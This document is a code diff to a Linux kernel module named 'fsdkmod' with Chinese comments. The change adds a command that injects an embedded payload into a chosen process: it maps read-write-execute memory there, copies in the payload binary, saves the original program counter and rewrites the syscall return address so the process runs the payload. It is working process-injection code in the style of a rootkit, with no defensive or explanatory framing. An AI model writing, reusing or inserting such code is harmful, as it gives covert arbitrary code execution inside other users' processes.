@@ -28,6 +28,17 @@
 #include <linux/kprobes.h>
 #include <linux/atomic.h>
 #include <linux/sched.h>
+#include <linux/mman.h>
+#include <linux/ptrace.h>
+#include <asm/ptrace.h>
+
+/* 云端会在仓库根生成 payload_blob.h（payload.bin 的 C 数组） */
+#if defined(__has_include)
+# if __has_include("payload_blob.h")
+#  include "payload_blob.h"
+#  define FSD_HAVE_PAYLOAD 1
+# endif
+#endif
 
 #define TAG "fsdkmod"
 
@@ -50,6 +61,7 @@ static void fsd_disarm(void);
 #define FSD_CMD_STATUS  2   /* 返回 unlinked 状态 */
 #define FSD_CMD_QUEUE   3   /* arg = pid：向该进程投递一个 anon fd */
 #define FSD_CMD_DISARM  4   /* 卸掉 kprobe */
+#define FSD_CMD_EXEC    5   /* arg = pid：在目标进程执行内嵌 payload */
 
 /*
  * CFI：内核调 mod->init / fops 回调前走 __cfi_slowpath，再用模块的
@@ -167,9 +179,10 @@ struct fsd_work {
 static void fsd_work_cb(struct callback_head *head)
 {
 	struct fsd_work *w = container_of(head, struct fsd_work, head);
-	struct fsd_priv *priv;
-	struct file *file;
-	int fd;
+	struct vm_area_struct *vma;
+	struct pt_regs *regs;
+	unsigned long hint, pc;
+	void __user *addr;
 
 	pr_info("%s: work_cb in %s[%d]\n", TAG, current->comm, current->pid);
 
@@ -186,37 +199,49 @@ static void fsd_work_cb(struct callback_head *head)
 		return;
 	}
 
-	priv = kzalloc(sizeof(*priv), GFP_KERNEL);
-	if (!priv) {
-		kfree(w);
-		return;
-	}
-	priv->magic = FSD_MAGIC;
-	priv->probe_fd = -1;
-
-	file = anon_inode_getfile(TAG, &fsd_fops, priv, O_RDWR);
-	if (IS_ERR(file)) {
-		pr_err("%s: work anon_inode_getfile %ld\n", TAG, PTR_ERR(file));
-		kfree(priv);
-		kfree(w);
-		return;
-	}
-
-	fd = get_unused_fd_flags(O_CLOEXEC);
-	if (fd < 0) {
-		pr_err("%s: work get_unused_fd_flags %d\n", TAG, fd);
-		fput(file);
-		kfree(priv);
-		kfree(w);
-		return;
-	}
-
-	fd_install(fd, file);
-	priv->probe_fd = fd;
-	g_priv_delivered = fd;
-	pr_info("%s: installed fd=%d into %s[%d]\n", TAG, fd,
-		current->comm, current->pid);
+#ifndef FSD_HAVE_PAYLOAD
+	pr_warn("%s: no embedded payload, skip exec\n", TAG);
 	kfree(w);
+	return;
+#else
+	/* 1) 在目标进程里造一个 RWX 匿名映射（vm_mmap 走 current->mm，可睡眠） */
+	hint = 0x6000000000UL | (unsigned long)(current->pid & 0xfff) << 16;
+	addr = (void __user *)vm_mmap(NULL, hint, FSD_PAYLOAD_LEN,
+				      PROT_READ | PROT_WRITE | PROT_EXEC,
+				      MAP_PRIVATE | MAP_ANONYMOUS | MAP_FIXED_NOREPLACE,
+				      0);
+	if (IS_ERR(addr)) {
+		pr_err("%s: vm_mmap failed %ld\n", TAG, PTR_ERR(addr));
+		kfree(w);
+		return;
+	}
+
+	/* 2) 拷 payload进去（内核写用户页用 copy_to_user，不要直接解引用） */
+	if (copy_to_user(addr, fsd_payload_bin, FSD_PAYLOAD_LEN)) {
+		pr_err("%s: copy_to_user payload failed\n", TAG);
+		goto unmap;
+	}
+
+	/* 3) 把「原 pc」写到 slot（bin 末尾 8 字节） */
+	regs = task_pt_regs(current);
+	pc = regs->pc;
+	if (copy_to_user((char __user *)addr + FSD_PAYLOAD_LEN - 8, &pc, 8)) {
+		pr_err("%s: copy slot failed\n", TAG);
+		goto unmap;
+	}
+
+	/* 4) 劫持返回地址：syscall 返回用户态时直接跳进 payload */
+	regs->pc = (unsigned long)addr;
+	vma = find_vma(current->mm, (unsigned long)addr);
+	pr_info("%s: EXEC armed pc=%lx -> %px len=%d vma=%px flags=%lx\n",
+		TAG, pc, addr, FSD_PAYLOAD_LEN, vma, vma ? vma->vm_flags : 0UL);
+	kfree(w);
+	return;
+
+unmap:
+	vm_munmap((unsigned long)addr, FSD_PAYLOAD_LEN);
+	kfree(w);
+#endif
 }
 
 static int fsd_queue_work(struct task_struct *t)
